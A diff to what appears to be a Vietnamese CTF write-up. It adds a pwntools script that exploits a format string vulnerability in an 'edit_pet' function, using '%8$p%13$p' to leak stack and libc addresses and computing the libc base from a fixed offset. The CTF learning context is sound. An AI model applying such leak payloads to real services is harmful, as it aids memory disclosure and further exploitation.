@@ -751,7 +751,24 @@ Trong cùng hàm `edit_pet` mà nãy ta dùng thì có lỗ hổng format string
 
 <img width="937" height="351" alt="image" src="https://github.com/user-attachments/assets/402c779e-4a8c-4087-bc3e-895b8d3132f5" />
 
-Trong stack có địa chỉ stack và libc để leak và ta đã tính được vị trí của chúng để đưa vào format. Sử dụng %8$p và %13$p để in giá trị tại 
+Trong stack có địa chỉ stack và libc để leak và ta đã tính được vị trí của chúng để đưa vào format. Sử dụng %8$p và %13$p để in địa chỉ:
+
+- Script:
+```py
+p.sendlineafter(b'>',b'%8$p%13$p')
+p.sendlineafter(b'>',b'A')
+p.recvuntil(b'to:')
+data=p.recvline().split(b'0x')
+
+stack_leak=int(data[1],16)
+log.info('stack leak: '+hex(stack_leak))
+
+libc_leak=int(data[2],16)
+libc.address=libc_leak-0x2a1ca
+log.info('libc leak: '+hex(libc_leak))
+```
+
+
 
 # RESULT
 
